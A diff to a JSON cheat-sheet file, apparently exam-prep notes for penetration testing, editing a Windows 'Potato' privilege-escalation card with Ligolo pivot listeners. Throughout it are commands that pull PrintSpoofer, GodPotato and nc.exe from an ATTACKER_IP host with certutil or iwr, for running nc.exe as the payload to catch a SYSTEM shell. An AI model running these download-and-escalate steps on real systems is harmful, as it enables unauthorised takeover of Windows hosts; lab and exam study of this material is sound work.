@@ -17614,7 +17614,7 @@
   "id": "v3-sa-39",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Token & privilege abuse (Potatoes)",
-  "description": "SeImpersonatePrivilege in whoami /priv is the single most common Windows escalation on the exam. Four moves, in order: serve the binaries and start a listener on Kali, pull the potato and nc.exe to the box, run the potato with nc.exe as the payload, catch SYSTEM. For a callback through Ligolo, set Callback IP on this card to the pivot host’s internal IP on the target network. The copyable callback commands will use it. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
+  "description": "SeImpersonatePrivilege in whoami /priv is the single most common Windows escalation on the exam. Four moves, in order: serve the binaries and start a listener on Kali, pull the potato and nc.exe to the box, run the potato with nc.exe as the payload, catch SYSTEM. For a callback through Ligolo, set Callback IP on this card to the pivot host’s internal IP on the target network. The copyable download and callback commands will use it. Set Ligolo listeners on that agent for HTTP port 8081 and callback port 443 and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "whoami /priv",
@@ -17640,7 +17640,7 @@
    },
    {
     "cmd": "cd ~/evil && python3 -m http.server 8081",
-    "explanation": "certutil's ERROR_WINHTTP_CANNOT_CONNECT means this was not running. ~/evil already holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe",
+    "explanation": "Run this in a separate Kali terminal. A download connection error can mean the server is stopped, the target cannot reach Kali directly, or the Ligolo 8081 listener is missing. ~/evil holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe.",
     "section": "KALI",
     "route": "evil-winrm",
     "env": "kali"
@@ -17729,7 +17729,18 @@
   "alternatives": [
    {
     "cmd": "listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp",
-    "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network and run this before the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
+    "explanation": "Only for a target behind Ligolo. In the proxy, select the agent on the target network. This forwards the reverse shell on port 443 to the Kali listener. Use that pivot host’s internal IP in the callback command. If you test TCP first, restart the one-shot Kali nc listener afterward.",
+    "workflow": true,
+    "section": "KALI",
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ],
+    "client": "ligolo"
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:8081 --to 127.0.0.1:8081 --tcp",
+    "explanation": "Only for HTTP downloads through Ligolo. Run in the Ligolo proxy on the same pivot agent; the target downloads from the pivot’s internal IP on port 8081, which forwards to the Kali Python server. Set Callback IP on this card to that pivot IP before copying the download commands.",
     "workflow": true,
     "section": "KALI",
     "route": [
@@ -17756,7 +17767,7 @@
    },
    {
     "cmd": "cd ~/evil && python3 -m http.server 8081",
-    "explanation": "certutil's ERROR_WINHTTP_CANNOT_CONNECT means this was not running. ~/evil already holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe",
+    "explanation": "Run this in a separate Kali terminal. A download connection error can mean the server is stopped, the target cannot reach Kali directly, or the Ligolo 8081 listener is missing. ~/evil holds PrintSpoofer64.exe, GodPotato-NET4.exe and nc.exe.",
     "section": "KALI",
     "route": "Rev shell (cmd)",
     "env": "kali"
@@ -17801,7 +17812,8 @@
     "route": [
      "evil-winrm",
      "Rev shell (cmd)"
-    ]
+    ],
+    "callback": true
    },
    {
     "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile %TEMP%\\ps.exe\"",
@@ -17812,7 +17824,8 @@
      "Rev shell (cmd)"
     ],
     "fallback": true,
-    "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato."
+    "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato.",
+    "callback": true
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe %TEMP%\\nc.exe\"",
@@ -17821,7 +17834,8 @@
     "route": [
      "evil-winrm",
      "Rev shell (cmd)"
-    ]
+    ],
+    "callback": true
    },
    {
     "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/nc.exe -OutFile %TEMP%\\nc.exe\"",
@@ -17832,7 +17846,8 @@
      "Rev shell (cmd)"
     ],
     "fallback": true,
-    "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato."
+    "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato.",
+    "callback": true
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/GodPotato-NET4.exe %TEMP%\\gp.exe\"",
@@ -17841,7 +17856,8 @@
     "route": [
      "evil-winrm",
      "Rev shell (cmd)"
-    ]
+    ],
+    "callback": true
    },
    {
     "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/GodPotato-NET4.exe -OutFile %TEMP%\\gp.exe\"",
@@ -17852,7 +17868,8 @@
      "Rev shell (cmd)"
     ],
     "fallback": true,
-    "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato."
+    "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato.",
+    "callback": true
    },
    {
     "cmd": "cmd /c \"copy \\\\tsclient\\evil\\PrintSpoofer64.exe %TEMP%\\ps.exe\"",
@@ -17866,14 +17883,16 @@
     "section": "DOWNLOAD",
     "route": "RDP",
     "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil",
+    "callback": true
    },
    {
     "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile %TEMP%\\ps.exe\"",
     "explanation": "The PowerShell form",
     "section": "DOWNLOAD",
     "route": "RDP",
-    "fallback": true
+    "fallback": true,
+    "callback": true
    },
    {
     "cmd": "cmd /c \"copy \\\\tsclient\\evil\\GodPotato-NET4.exe %TEMP%\\gp.exe\"",
@@ -17887,14 +17906,16 @@
     "section": "DOWNLOAD",
     "route": "RDP",
     "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil",
+    "callback": true
    },
    {
     "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/GodPotato-NET4.exe -OutFile %TEMP%\\gp.exe\"",
     "explanation": "The PowerShell form",
     "section": "DOWNLOAD",
     "route": "RDP",
-    "fallback": true
+    "fallback": true,
+    "callback": true
    },
    {
     "cmd": "cmd /c \"copy \\\\tsclient\\evil\\nc.exe %TEMP%\\nc.exe\"",
